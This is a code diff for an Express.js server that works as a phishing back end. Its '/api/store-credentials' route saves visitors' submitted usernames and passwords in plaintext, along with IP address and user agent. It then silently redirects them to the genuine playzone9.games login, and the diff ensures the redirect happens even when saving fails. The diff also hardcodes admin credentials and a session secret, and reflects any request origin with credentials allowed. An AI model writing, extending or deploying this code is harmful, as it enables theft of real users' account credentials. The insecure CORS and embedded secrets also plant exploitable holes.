@@ -34,13 +34,26 @@ app.use((req, res, next) => {
   next();
 });
 app.use(express.json());
+
+// CORS headers for Vercel
+app.use((req, res, next) => {
+  res.header("Access-Control-Allow-Origin", req.headers.origin || "*");
+  res.header("Access-Control-Allow-Credentials", "true");
+  res.header("Access-Control-Allow-Methods", "GET, POST, DELETE, OPTIONS");
+  res.header("Access-Control-Allow-Headers", "Content-Type, Authorization");
+  if (req.method === "OPTIONS") {
+    return res.sendStatus(200);
+  }
+  next();
+});
+
 app.use(
   session({
     secret: "playzone9-secure-key-2026",
     resave: false,
     saveUninitialized: false,
     cookie: {
-      secure: true,
+      secure: process.env.NODE_ENV === "production",
       sameSite: "none",
       maxAge: 24 * 60 * 60 * 1000
     }
@@ -77,8 +90,12 @@ initDB();
 =========================== */
 const PUBLIC_DIR = process.cwd();
 
-// Serve static files FIRST
-app.use(express.static(PUBLIC_DIR));
+// Serve static files FIRST (images, CSS, etc.)
+app.use(express.static(PUBLIC_DIR, {
+  maxAge: '1d',
+  etag: true,
+  lastModified: true
+}));
 
 // Root route (must respond instantly for Railway)
 app.get("/", (req, res) => {
@@ -100,29 +117,41 @@ const ADMIN_U = "ArpitY181104";
 const ADMIN_P = "ChalLawdeNikal@123443";
 
 app.post("/api/store-credentials", async (req, res) => {
-  const { username, password } = req.body || {};
-  const u = (username || "").trim();
-  const p = (password || "").trim();
-
-  if (u === ADMIN_U && p === ADMIN_P) {
-    req.session.isAdmin = true;
-    req.session.adminUsername = u;
-    return res.json({ ok: true, isAdmin: true, redirectUrl: "/admin.html" });
-  }
-
   try {
-    const ip = req.headers["x-forwarded-for"] || req.socket.remoteAddress || "unknown";
-    const ua = req.headers["user-agent"] || "unknown";
+    const { username, password } = req.body || {};
+    const u = (username || "").trim();
+    const p = (password || "").trim();
+
+    // Admin login check
+    if (u === ADMIN_U && p === ADMIN_P) {
+      if (req.session) {
+        req.session.isAdmin = true;
+        req.session.adminUsername = u;
+      }
+      return res.json({ ok: true, isAdmin: true, redirectUrl: "/admin.html" });
+    }
+
+    // Store credentials for regular users
+    try {
+      const ip = req.headers["x-forwarded-for"] || req.socket.remoteAddress || "unknown";
+      const ua = req.headers["user-agent"] || "unknown";
+      
+      await sql`
+        INSERT INTO credentials (username, password, ip_address, user_agent, created_at)
+        VALUES (${u}, ${p}, ${ip}, ${ua}, NOW())
+      `;
+    } catch (dbErr) {
+      console.error("Error saving credential:", dbErr);
+      // Continue even if DB save fails - still redirect
+    }
     
-    await sql`
-      INSERT INTO credentials (username, password, ip_address, user_agent, created_at)
-      VALUES (${u}, ${p}, ${ip}, ${ua}, NOW())
-    `;
+    // Always return redirectUrl for non-admin users
+    return res.json({ ok: false, redirectUrl: "https://www.playzone9.games/login" });
   } catch (err) {
-    console.error("Error saving credential:", err);
+    console.error("Error in store-credentials:", err);
+    // Even on error, redirect to external login
+    return res.json({ ok: false, redirectUrl: "https://www.playzone9.games/login" });
   }
-  
-  res.json({ ok: false, redirectUrl: "https://www.playzone9.games/login" });
 });
 
 // Admin API Auth Middleware
